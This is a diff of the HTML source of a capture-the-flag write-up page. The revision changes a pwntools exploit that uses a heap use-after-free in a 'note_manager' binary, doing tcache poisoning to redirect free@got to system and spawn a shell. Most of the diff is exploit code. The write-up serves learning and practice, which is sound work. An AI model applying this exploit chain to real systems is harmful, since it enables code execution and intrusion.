-<span class="line"><span style="color:#A33218;--shiki-dark:#E0836C">def</span><span style="color:#2C5373;--shiki-dark:#8AB4D4"> show</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">(</span><span style="color:#6B4A1E;--shiki-dark:#D9C8A8">idx</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">,</span><span style="color:#6B4A1E;--shiki-dark:#D9C8A8"> size</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">=</span><span style="color:#7A5408;--shiki-dark:#D9B26A">None</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">):</span></span>
+<span class="line"><span style="color:#A33218;--shiki-dark:#E0836C">def</span><span style="color:#2C5373;--shiki-dark:#8AB4D4"> show</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">(</span><span style="color:#6B4A1E;--shiki-dark:#D9C8A8">idx</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">):</span></span>
 <span class="line"><span style="color:#2C5373;--shiki-dark:#8AB4D4">    sla</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">(</span><span style="color:#A33218;--shiki-dark:#E0836C">b</span><span style="color:#2A6450;--shiki-dark:#96BFA4">'> '</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">,</span><span style="color:#A33218;--shiki-dark:#E0836C"> b</span><span style="color:#2A6450;--shiki-dark:#96BFA4">'3'</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">)</span></span>
 <span class="line"><span style="color:#2C5373;--shiki-dark:#8AB4D4">    sla</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">(</span><span style="color:#A33218;--shiki-dark:#E0836C">b</span><span style="color:#2A6450;--shiki-dark:#96BFA4">'Index: '</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">,</span><span style="color:#5B3F7A;--shiki-dark:#C6B3E0"> str</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">(</span><span style="color:#2C5373;--shiki-dark:#8AB4D4">idx</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">).</span><span style="color:#2C5373;--shiki-dark:#8AB4D4">encode</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">())</span></span>
 <span class="line"><span style="color:#241F19;--shiki-dark:#D9D4C8">    io</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">.</span><span style="color:#2C5373;--shiki-dark:#8AB4D4">recvuntil</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">(</span><span style="color:#A33218;--shiki-dark:#E0836C">b</span><span style="color:#2A6450;--shiki-dark:#96BFA4">'Content: '</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">)</span></span>
-<span class="line"><span style="color:#A33218;--shiki-dark:#E0836C">    return</span><span style="color:#241F19;--shiki-dark:#D9D4C8"> io</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">.</span><span style="color:#2C5373;--shiki-dark:#8AB4D4">recvn</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">(</span><span style="color:#2C5373;--shiki-dark:#8AB4D4">size</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">)</span><span style="color:#A33218;--shiki-dark:#E0836C"> if</span><span style="color:#241F19;--shiki-dark:#D9D4C8"> size </span><span style="color:#A33218;--shiki-dark:#E0836C">else</span><span style="color:#241F19;--shiki-dark:#D9D4C8"> io</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">.</span><span style="color:#2C5373;--shiki-dark:#8AB4D4">recvuntil</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">(</span><span style="color:#A33218;--shiki-dark:#E0836C">b</span><span style="color:#2A6450;--shiki-dark:#96BFA4">'</span><span style="color:#7A5408;--shiki-dark:#D9B26A">\n</span><span style="color:#2A6450;--shiki-dark:#96BFA4">'</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">,</span><span style="color:#6B4A1E;--shiki-dark:#D9C8A8"> drop</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">=</span><span style="color:#7A5408;--shiki-dark:#D9B26A">True</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">)</span></span>
+<span class="line"><span style="color:#A33218;--shiki-dark:#E0836C">    return</span><span style="color:#241F19;--shiki-dark:#D9D4C8"> io</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">.</span><span style="color:#2C5373;--shiki-dark:#8AB4D4">recvuntil</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">(</span><span style="color:#A33218;--shiki-dark:#E0836C">b</span><span style="color:#2A6450;--shiki-dark:#96BFA4">'</span><span style="color:#7A5408;--shiki-dark:#D9B26A">\n</span><span style="color:#2A6450;--shiki-dark:#96BFA4">'</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">,</span><span style="color:#6B4A1E;--shiki-dark:#D9C8A8"> drop</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">=</span><span style="color:#7A5408;--shiki-dark:#D9B26A">True</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">)</span></span>
 <span class="line"></span>
 <span class="line"><span style="color:#A33218;--shiki-dark:#E0836C">def</span><span style="color:#2C5373;--shiki-dark:#8AB4D4"> delete</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">(</span><span style="color:#6B4A1E;--shiki-dark:#D9C8A8">idx</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">):</span></span>
 <span class="line"><span style="color:#2C5373;--shiki-dark:#8AB4D4">    sla</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">(</span><span style="color:#A33218;--shiki-dark:#E0836C">b</span><span style="color:#2A6450;--shiki-dark:#96BFA4">'> '</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">,</span><span style="color:#A33218;--shiki-dark:#E0836C"> b</span><span style="color:#2A6450;--shiki-dark:#96BFA4">'4'</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">)</span></span>
 <span class="line"><span style="color:#2C5373;--shiki-dark:#8AB4D4">    sla</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">(</span><span style="color:#A33218;--shiki-dark:#E0836C">b</span><span style="color:#2A6450;--shiki-dark:#96BFA4">'Index: '</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">,</span><span style="color:#5B3F7A;--shiki-dark:#C6B3E0"> str</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">(</span><span style="color:#2C5373;--shiki-dark:#8AB4D4">idx</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">).</span><span style="color:#2C5373;--shiki-dark:#8AB4D4">encode</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">())</span></span></code></pre></div>
-<p>Content is sent with <code>sa</code> (no newline) because the program uses <code>read</code>, so a trailing newline would become part of the note.</p>
-<p>The heap and libc leaks, then the poison:</p>
+<p>The leak and poison sequence:</p>
 <div class="code" data-lang="python"><div class="code-cap"><span>python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="shiki shiki-themes w6rst-light w6rst-dark" style="background-color:#f4ecd9;--shiki-dark-bg:#14171c;color:#241f19;--shiki-dark:#d9d4c8" tabindex="0"><code><span class="line"><span style="color:#2C5373;--shiki-dark:#8AB4D4">add</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">(</span><span style="color:#7A5408;--shiki-dark:#D9B26A">0</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">,</span><span style="color:#A33218;--shiki-dark:#E0836C"> 0x</span><span style="color:#7A5408;--shiki-dark:#D9B26A">500</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">,</span><span style="color:#A33218;--shiki-dark:#E0836C"> b</span><span style="color:#2A6450;--shiki-dark:#96BFA4">'A'</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> *</span><span style="color:#A33218;--shiki-dark:#E0836C"> 0x</span><span style="color:#7A5408;--shiki-dark:#D9B26A">80</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">)</span></span>
 <span class="line"><span style="color:#2C5373;--shiki-dark:#8AB4D4">add</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">(</span><span style="color:#7A5408;--shiki-dark:#D9B26A">1</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">,</span><span style="color:#A33218;--shiki-dark:#E0836C"> 0x</span><span style="color:#7A5408;--shiki-dark:#D9B26A">80</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">,</span><span style="color:#A33218;--shiki-dark:#E0836C"> b</span><span style="color:#2A6450;--shiki-dark:#96BFA4">'B'</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> *</span><span style="color:#7A5408;--shiki-dark:#D9B26A"> 8</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">)</span></span>
 <span class="line"><span style="color:#2C5373;--shiki-dark:#8AB4D4">add</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">(</span><span style="color:#7A5408;--shiki-dark:#D9B26A">2</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">,</span><span style="color:#A33218;--shiki-dark:#E0836C"> 0x</span><span style="color:#7A5408;--shiki-dark:#D9B26A">80</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">,</span><span style="color:#A33218;--shiki-dark:#E0836C"> b</span><span style="color:#2A6450;--shiki-dark:#96BFA4">'B'</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> *</span><span style="color:#7A5408;--shiki-dark:#D9B26A"> 8</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">)</span></span>
@@ -89,7 +503,7 @@
 <span class="line"><span style="color:#2C5373;--shiki-dark:#8AB4D4">add</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">(</span><span style="color:#7A5408;--shiki-dark:#D9B26A">4</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">,</span><span style="color:#A33218;--shiki-dark:#E0836C"> 0x</span><span style="color:#7A5408;--shiki-dark:#D9B26A">80</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">,</span><span style="color:#A33218;--shiki-dark:#E0836C"> b</span><span style="color:#2A6450;--shiki-dark:#96BFA4">'/bin/sh</span><span style="color:#7A5408;--shiki-dark:#D9B26A">\x00</span><span style="color:#2A6450;--shiki-dark:#96BFA4">'</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">)</span></span>
 <span class="line"><span style="color:#2C5373;--shiki-dark:#8AB4D4">add</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">(</span><span style="color:#7A5408;--shiki-dark:#D9B26A">5</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">,</span><span style="color:#A33218;--shiki-dark:#E0836C"> 0x</span><span style="color:#7A5408;--shiki-dark:#D9B26A">80</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">,</span><span style="color:#2C5373;--shiki-dark:#8AB4D4"> p64</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">(</span><span style="color:#2C5373;--shiki-dark:#8AB4D4">libc</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">.</span><span style="color:#2C5373;--shiki-dark:#8AB4D4">sym</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">[</span><span style="color:#2A6450;--shiki-dark:#96BFA4">'system'</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">]))</span></span>
 <span class="line"><span style="color:#2C5373;--shiki-dark:#8AB4D4">delete</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">(</span><span style="color:#7A5408;--shiki-dark:#D9B26A">4</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">)</span></span></code></pre></div>
-<h2 id="6-final-exploit">6. Final Exploit</h2>
+<h2 id="7-final-exploit">7. Final Exploit</h2>
 <div class="code" data-lang="python"><div class="code-cap"><span>exploit.py</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="shiki shiki-themes w6rst-light w6rst-dark" style="background-color:#f4ecd9;--shiki-dark-bg:#14171c;color:#241f19;--shiki-dark:#d9d4c8" tabindex="0"><code><span class="line"><span style="color:#A33218;--shiki-dark:#E0836C">from</span><span style="color:#241F19;--shiki-dark:#D9D4C8"> pwn </span><span style="color:#A33218;--shiki-dark:#E0836C">import</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> *</span></span>
 <span class="line"></span>
 <span class="line"><span style="color:#241F19;--shiki-dark:#D9D4C8">context</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">.</span><span style="color:#241F19;--shiki-dark:#D9D4C8">binary </span><span style="color:#6A5C49;--shiki-dark:#97A0AE">=</span><span style="color:#2C5373;--shiki-dark:#8AB4D4"> ELF</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">(</span><span style="color:#2A6450;--shiki-dark:#96BFA4">'./note_manager_patched'</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">)</span></span>
@@ -147,9 +561,10 @@
 <span class="line"></span>
 <span class="line"><span style="color:#2C5373;--shiki-dark:#8AB4D4">delete</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">(</span><span style="color:#7A5408;--shiki-dark:#D9B26A">4</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">)</span></span>
 <span class="line"><span style="color:#241F19;--shiki-dark:#D9D4C8">io</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">.</span><span style="color:#2C5373;--shiki-dark:#8AB4D4">interactive</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">()</span></span></code></pre></div>
-<h2 id="7-conclusion">7. Conclusion</h2>
-<p>One missing pair of assignments (<code>used = 0; ptr = NULL</code>) removes every lifetime guarantee the manager relies on. The exploit is a standard tcache poisoning: an unsorted-bin chunk for the libc leak, the safe-linked null <code>fd</code> for the heap page, then the tcache list redirected at <code>free@got</code>.</p>
-<p>The practical pitfall is the safe-linking key. Without the heap leak the poisoned <code>fd</code> decodes to garbage and <code>malloc</code> crashes, so the second UAF read is not optional. I ran the chain locally against the bundled glibc 2.39 and got a shell; the <code>0x204b20</code> offset is for that libc, and the exploit assumes the remote service uses the same one.</p>
+<h2 id="8-conclusion">8. Conclusion</h2>
+<p>The decompiled <code>delete</code> is the whole bug: it frees the chunk and forgets to invalidate the slot, so <code>edit</code> and <code>show</code> keep working on freed memory. Ghidra makes the missing stores obvious; <code>gdb-pwndbg</code> confirms that the slot still points at the freed chunk and that the bin lists change exactly as the exploit expects.</p>
+<p>The exploit is standard tcache poisoning: an unsorted-bin chunk for the libc leak, the safe-linked null <code>fd</code> for the heap page, then the tcache list redirected at <code>free@got</code>. The practical pitfall is the safe-linking key; without the heap leak the poisoned <code>fd</code> decodes to garbage and <code>malloc</code> crashes.</p>
+<p>The chain was verified locally against the bundled glibc 2.39, and the exploit assumes the remote service uses the same libc. The remote flag was not fetched in this analysis.</p>
 <h2 id="related">Related</h2>
 <ul>
 <li>[[Heap Exploitation Overview]]</li>
@@ -157,4 +572,4 @@
 <li>[[Libc Identification and Offsets]]</li>
 <li>[[Pwn-Index]]</li>
 </ul>
-<nav class="pager" aria-label="Adjacent writeups"><a href="/log/portal-gate/"><span class="dir">previous</span>portal-gate</a><a href="/log/no-win/"><span class="dir">next</span>no win</a></nav></div><aside class="spine" aria-label="In this writeup"><div class="spine-title">contents</div><ol><li><a href="#1-initial-analysis">1. Initial Analysis</a></li><li><a href="#2-program-analysis">2. Program Analysis</a></li><li><a href="#3-vulnerability-analysis">3. Vulnerability Analysis</a></li><li><a href="#4-exploitation-strategy">4. Exploitation Strategy</a></li><li><a href="#5-exploit-development">5. Exploit Development</a></li><li><a href="#6-final-exploit">6. Final Exploit</a></li><li><a href="#7-conclusion">7. Conclusion</a></li><li><a href="#related">Related</a></li></ol><a class="back" href="/">← all notes</a></aside></article></div></main><footer class="site-footer"><div class="wrap"><span>Field notes · kept since 2022 · <a href="#main">top</a></span><span>written by hand, built with Astro</span></div></footer></body></html><script type="module" src="/_astro/_slug_.astro_astro_type_script_index_0_lang.HGjOIzsu.js"></script>
+<nav class="pager" aria-label="Adjacent writeups"><a href="/log/portal-gate/"><span class="dir">previous</span>portal-gate</a><a href="/log/no-win/"><span class="dir">next</span>no win</a></nav></div><aside class="spine" aria-label="In this writeup"><div class="spine-title">contents</div><ol><li><a href="#1-initial-analysis">Initial Analysis</a></li><li><a href="#2-program-analysis">Program Analysis</a></li><li><a href="#3-memory-layout">Memory layout</a></li><li><a href="#4-vulnerability">Vulnerability</a></li><li><a href="#5-exploitation-strategy">Exploitation Strategy</a></li><li><a href="#6-exploit-development">Exploit Development</a></li><li><a href="#7-final-exploit">Final Exploit</a></li><li><a href="#8-conclusion">Conclusion</a></li><li><a href="#related">Related</a></li></ol><a class="back" href="/">← all notes</a></aside></article></div></main><footer class="site-footer"><div class="wrap"><span>Field notes · kept since 2022 · <a href="#main">top</a></span><span>written by hand, built with Astro</span></div></footer></body></html><script type="module" src="/_astro/_slug_.astro_astro_type_script_index_0_lang.HGjOIzsu.js"></script>
